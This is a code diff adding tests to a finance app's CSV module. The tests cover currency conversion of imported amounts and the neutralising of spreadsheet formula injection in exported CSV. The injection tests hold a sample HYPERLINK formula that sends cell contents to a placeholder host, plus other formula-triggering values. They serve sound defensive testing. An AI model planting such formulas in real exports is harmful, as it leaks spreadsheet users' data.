@@ -1,5 +1,6 @@
 import { describe, it, expect } from 'vitest';
 import {
+  amountsInBase,
   parseDelimited,
   detectDelimiter,
   stripBom,
@@ -12,6 +13,7 @@ import {
   summarise,
   looksLikeHeader,
   guessMapping,
+  toCsv,
   type ColumnMapping,
 } from './csvImport';
 import type { Transaction } from '../types/finance';
@@ -420,5 +422,39 @@ describe('guessMapping', () => {
     const m = guessMapping(['Date', 'Description', 'Debit', 'Credit']);
     expect(m[2]).toBe('debit');
     expect(m[3]).toBe('credit');
+  });
+});
+
+// v1.22 (NCC#254) — a statement imported into an account in another currency.
+describe('amountsInBase', () => {
+  // 1 USD = 0.9 EUR
+  const convert = (a: number, from: string, to: string) => (from === 'USD' && to === 'EUR' ? a * 0.9 : null);
+
+  it('converts every amount from the account currency to the base', () => {
+    expect(amountsInBase([1000, 12.5], 'USD', 'EUR', convert)).toEqual([900, 11.25]);
+  });
+
+  it('leaves amounts alone when the account is in the base currency', () => {
+    expect(amountsInBase([1000], 'EUR', 'EUR', () => null)).toEqual([1000]);
+  });
+
+  it('imports nothing when a rate is missing', () => {
+    expect(amountsInBase([1000], 'SEK', 'EUR', convert)).toBeNull();
+  });
+});
+
+describe('toCsv formula neutralisation (limecore#99)', () => {
+  const tx = (description: string, notes = ''): Transaction =>
+    ({ id: 'x', type: 'expense', amount: 12, date: '2026-11-01', description, notes }) as unknown as Transaction;
+
+  it('prefixes text cells that a spreadsheet would run as a formula', () => {
+    const out = toCsv([tx('=HYPERLINK("https://e/?"&B2,"x")', '+1'), tx('@SUM(A1)', '-2')], () => 'Food');
+    const lines = out.split('\n');
+    expect(lines[1]).toBe(`2026-11-01,"'=HYPERLINK(""https://e/?""&B2,""x"")",-12.00,Food,'+1`);
+    expect(lines[2]).toBe("2026-11-01,'@SUM(A1),-12.00,Food,'-2");
+  });
+
+  it('leaves ordinary text and the numeric amount alone', () => {
+    expect(toCsv([tx('Coffee')], () => 'Food').split('\n')[1]).toBe('2026-11-01,Coffee,-12.00,Food,');
   });
 });
